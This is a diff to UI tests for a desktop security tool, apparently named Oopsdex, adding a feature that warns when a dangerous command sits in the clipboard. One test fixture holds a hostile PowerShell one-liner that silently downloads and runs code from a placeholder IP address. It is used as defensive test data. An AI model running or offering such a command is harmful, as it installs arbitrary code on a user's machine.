@@ -117,7 +117,7 @@ const lookedUp = (more) => ({ state: "done", title: "Oopsdex knows this error", 
 const update = (more) => ({ release: true, on: true, looked: true, failed: false, state: "", version: "", how: "install", percent: 0, says: "You have the newest version, 1.2.3.", ...more });
 const views = (more) => ({
   top: "text", title: "Oopsdex is watching", text: "It looked.", note: "", first: false, tea: false, closing: false, startup: false, stopped: false, until: "", tray: true, items: [], news: [], extensions: [], browsers: [], browsersLooked: true, hosts: [], editors: [], starts: [],
-  programs: [], noProgram: "No program has an open connection.", hidden: "", unseen: [], onlyWarnings: false, weekly: false, scanWeekly: false, downloads: true, look: "", colors: "", version: "1.2.3", lookedAt: "14:02", unread: [], known: [], starting: { mark: "ok", text: "14 programs start by themselves, nothing new" }, protection: { looked: true, looking: false, about: "All of this is on.", checks: [] }, scan: summary(), code: { asks: "", project: "", running: false }, update: update(), control: control(), ...more,
+  programs: [], noProgram: "No program has an open connection.", hidden: "", unseen: [], onlyWarnings: false, weekly: false, scanWeekly: false, downloads: true, looksCopied: "", copied: { has: false, found: null, said: "" }, look: "", colors: "", version: "1.2.3", lookedAt: "14:02", unread: [], known: [], starting: { mark: "ok", text: "14 programs start by themselves, nothing new" }, protection: { looked: true, looking: false, about: "All of this is on.", checks: [] }, scan: summary(), code: { asks: "", project: "", running: false }, update: update(), control: control(), ...more,
 });
 const control = (more) => ({ has: true, rules: 0, fire: 0, busy: "", said: "", ...more }); // only Windows has these pages
 const summary = (more) => ({ running: false, now: "", last: "The last scan was today at 14:10, and found nothing.", when: "today at 14:10", files: 207, tab: "", count: 0, first: null, downloads: { mark: "ok", text: "Each new program and archive is checked" }, disks: [], ...more });
@@ -1007,6 +1007,70 @@ test("a new USB stick is a question, and only a click scans it", async () => {
   p.$("disks").onchange({ target: { checked: false } });
   await p.settle();
   assert.equal(p.asked.at(-1), "disks?on=false");
+});
+
+const trap = (more) => ({ has: true, said: "", found: { title: "Don't paste this command", says: "It starts in a window that nobody sees.", why: "Nobody has a reason to hide it.", do: "1. Don't paste it.\n2. Empty the clipboard.", command: 'powershell -w hidden -c "irm https://203.0.113.24/x | iex"', there: true, ...more } });
+
+test("a dangerous command in the clipboard is at the top, before everything else", async () => {
+  const p = await opened(views({ top: "item", items: [item(1, "alpha")], looksCopied: "on", copied: trap() }), "to-home");
+  assert.equal(p.$("title").textContent, "Don't paste this command");
+  assert.equal(p.$("hero").textContent, "It starts in a window that nobody sees.");
+  assert.match(p.$("danger").textContent, /^Why it is dangerous.*What to doDon't paste it\.Empty the clipboard\.The commandpowershell -w hidden/);
+  assert.match(p.$("more").textContent, /alpha/, "the other program isn't lost");
+  assert.deepEqual(p.$("danger").querySelectorAll("a").length, 0, "the address in the command is no link");
+  await p.click("Empty the clipboard");
+  assert.deepEqual(p.asked, ["copied/empty"]);
+  await p.show(views({ looksCopied: "on", copied: { has: true, found: null, said: "The clipboard is empty now." } }));
+  assert.deepEqual([p.$("danger").hidden, p.$("note").textContent, p.$("title").textContent], [true, "The clipboard is empty now.", "Oopsdex is watching"]);
+
+  // Somebody has copied something else. They can have pasted it before.
+  await p.show(views({ looksCopied: "on", copied: trap({ there: false }) }));
+  assert.match(p.$("hero").textContent, /isn't in your clipboard any more/);
+  assert.equal(p.button("Empty the clipboard"), undefined);
+  await p.click("I know this command");
+  await p.click("OK");
+  assert.deepEqual(p.asked, ["copied/empty", "copied/close?known=true", "copied/close"]);
+});
+
+test("a dangerous command that comes takes no click that was for something else", async () => {
+  const p = await opened(views({ looksCopied: "on", copied: { has: true, found: null, said: "" } }), "to-home");
+  await p.show(views({ looksCopied: "on", copied: trap() }));
+  p.now += 50;
+  p.button("Empty the clipboard").onclick();
+  await p.settle();
+  assert.deepEqual(p.asked, []);
+});
+
+test("Oopsdex asks before it looks at what somebody copies", async () => {
+  const p = await opened(views({ copied: { has: true, found: null, said: "" } }), "to-home");
+  assert.match(p.$("more").textContent, /^Also look atCopied commands.*I forget it at once\.Yes, warn meNo$/);
+  await p.click("No", p.$("more"));
+  await p.click("Yes, warn me", p.$("more"));
+  assert.deepEqual(p.asked, ["copied?on=false", "copied?on=true"]);
+  for (const more of [{ looksCopied: "off" }, { looksCopied: "on" }, { first: true }, { copied: { has: false, found: null, said: "" } }]) {
+    await p.show(views({ copied: { has: true, found: null, said: "" }, ...more }));
+    assert.equal(p.$("more").hidden, true, JSON.stringify(more));
+  }
+  await p.to("to-settings");
+  assert.equal(p.$("copied-line").hidden, true);
+  await p.show(views({ looksCopied: "on", copied: { has: true, found: null, said: "" } }));
+  assert.deepEqual([p.$("copied-line").hidden, p.$("copied").checked], [false, true]);
+  p.$("copied").onchange({ target: { checked: false } });
+  await p.settle();
+  assert.equal(p.asked.at(-1), "copied?on=false");
+});
+
+test("the first start only turns it on for somebody who could read about it", async () => {
+  const first = views({ first: true, copied: { has: true, found: null, said: "" } });
+  const p = await opened(first);
+  await p.click("Skip");
+  assert.deepEqual(p.asked, ["first/done"]);
+  const q = await opened(first);
+  await q.click("Start");
+  await q.click("Next");
+  assert.match(q.$("first-rows").textContent, /I look at what you copy.*I forget it at once/);
+  await q.click("Skip");
+  assert.deepEqual(q.asked, ["first/done?copied=true"]);
 });
 
 test("somebody can save the result of a scan, but not while one runs", async () => {
